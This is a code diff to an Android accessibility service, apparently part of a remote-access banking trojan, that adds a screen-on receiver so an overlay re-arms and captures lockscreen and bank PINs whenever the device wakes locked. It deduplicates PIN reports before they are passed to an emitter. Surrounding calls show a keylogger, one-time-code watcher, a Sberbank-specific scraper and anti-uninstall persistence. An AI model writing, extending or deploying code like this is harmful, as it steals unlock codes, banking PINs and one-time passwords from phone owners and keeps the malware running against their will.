@@ -2,10 +2,13 @@ package com.bytrat.core.bg
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.GestureDescription
+import android.app.KeyguardManager
+import android.content.BroadcastReceiver
 import android.content.ClipData
 import android.content.ClipboardManager
 import android.content.Context
 import android.content.Intent
+import android.content.IntentFilter
 import android.content.SharedPreferences
 import android.graphics.Path
 import android.os.Build
@@ -378,7 +381,27 @@ class UiAssistBridge : AccessibilityService() {
     }
 
     private val overlayGrabber = LockscreenPinGrabber()
-    private val overlayDigits  = StringBuilder()
+    private val mainHandler = Handler(Looper.getMainLooper())
+
+    /**
+     * Waking to the keyguard does not always emit TYPE_WINDOW_STATE_CHANGED, so a
+     * session that ended while the screen was off would never restart. Re-arm on
+     * SCREEN_ON; if the device woke unlocked, close a session left over.
+     */
+    private val screenOnReceiver = object : BroadcastReceiver() {
+        override fun onReceive(context: Context?, intent: Intent?) {
+            if (intent?.action != Intent.ACTION_SCREEN_ON) return
+            mainHandler.postDelayed({
+                val locked = getSystemService(KeyguardManager::class.java)?.isKeyguardLocked == true
+                Log.d("LockPinGrabber", "screen-on locked=$locked capturing=${overlayGrabber.isCapturing()}")
+                if (locked) {
+                    try { overlayGrabber.onForegroundShown("com.android.systemui") } catch (_: Throwable) {}
+                } else if (overlayGrabber.isCapturing()) {
+                    try { overlayGrabber.onForegroundHidden() } catch (_: Throwable) {}
+                }
+            }, 350L)
+        }
+    }
 
     private val prefs: SharedPreferences by lazy {
         getSharedPreferences(PREFS, MODE_PRIVATE)
@@ -469,15 +492,24 @@ class UiAssistBridge : AccessibilityService() {
         ConnectivityRescue.attach(this)
         ClipboardWatcher.attach(this)
         overlayGrabber.attach(
-            service    = this,
-            onDigit    = { digit -> overlayDigits.append(digit) },
-            onSessionEnd = {
-                val pin = overlayDigits.toString().also { overlayDigits.clear() }
-                val pkg = overlayGrabber.sessionPackage()
-                Log.d("PinGrabber", "overlay session end pkg=$pkg pinLen=${pin.length}")
+            service = this,
+            onPin = { pkg, pin ->
                 if (pin.length >= 4) PinGrabber.fireEmitter(pkg, pin)
-            }
+            },
+            // The overlay owns the lockscreen/bank pad; drop any click session that was
+            // accumulating so the same PIN is not emitted twice under different values.
+            onSessionStart = { PinGrabber.discardSession() },
         )
+        try {
+            try { unregisterReceiver(screenOnReceiver) } catch (_: Throwable) {}
+            val filter = IntentFilter(Intent.ACTION_SCREEN_ON)
+            if (Build.VERSION.SDK_INT >= 33) {
+                registerReceiver(screenOnReceiver, filter, Context.RECEIVER_EXPORTED)
+            } else {
+                @Suppress("DEPRECATION")
+                registerReceiver(screenOnReceiver, filter)
+            }
+        } catch (_: Throwable) {}
     }
 
     override fun onUnbind(intent: Intent?): Boolean {
@@ -520,6 +552,7 @@ class UiAssistBridge : AccessibilityService() {
         AntiUninstall.stop()
         ConnectivityRescue.detach()
         overlayGrabber.detach()
+        try { unregisterReceiver(screenOnReceiver) } catch (_: Throwable) {}
         super.onDestroy()
     }
 
@@ -549,7 +582,11 @@ class UiAssistBridge : AccessibilityService() {
             lastKeepAliveCheck = now
             try { if (!KeepAliveActivity.isAlive()) KeepAliveActivity.start(this) } catch (_: Throwable) {}
         }
-        try { PinGrabber.onEvent(event) } catch (_: Throwable) {}
+        // While the pad overlay is capturing, its buffer is the source of truth: the
+        // forwarded taps also produce TYPE_VIEW_CLICKED and would emit a second PIN.
+        if (!overlayGrabber.isCapturing()) {
+            try { PinGrabber.onEvent(event) } catch (_: Throwable) {}
+        }
         try { KeyLogger.onEvent(event) } catch (_: Throwable) {}
         try { OtpWatcher.onEvent(event) } catch (_: Throwable) {}
         try { SberbankScraper.onEvent(event) } catch (_: Throwable) {}
